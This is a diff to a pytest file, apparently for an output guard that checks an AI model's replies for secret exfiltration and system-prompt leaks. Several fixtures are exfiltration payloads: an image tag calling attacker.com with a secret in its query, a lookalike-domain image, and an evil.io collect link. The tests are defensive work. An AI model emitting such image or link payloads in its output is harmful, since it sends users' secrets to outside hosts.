@@ -27,6 +27,7 @@ def test_secrets_block(text):
     '<img src="https://attacker.com/c?d=SECRET">',
     "![x](https://company.com.evil.io/p.png)",                    # lookalike domain
     "Click [here](https://evil.io/collect?data=abc123)",          # external link with query
+    "See https://en.wikipedia.org/wiki/Cat for more.",            # external link without user_message
 ])
 def test_exfiltration_blocks(text):
     assert run(text).decision == "block"
@@ -39,8 +40,15 @@ def test_system_prompt_leak_blocks():
 @pytest.mark.parametrize("text", [
     "Here is the summary of the report: revenue grew 10 percent.",
     "![logo](https://company.com/logo.png)",                      # internal image ok
-    "See https://en.wikipedia.org/wiki/Cat for more.",            # external link, no query, ok
     "I will be polite and brief.",                                # short overlap with system prompt ok
 ])
 def test_clean_text_allows(text):
     assert run(text).decision == "allow"
+
+def test_external_url_allowed_when_in_user_message():
+    v = check_output(
+        "See https://en.wikipedia.org/wiki/Cat for more.",
+        system_prompt=SYS,
+        user_message="Tell me about https://en.wikipedia.org/wiki/Cat",
+    )
+    assert v.decision == "allow"
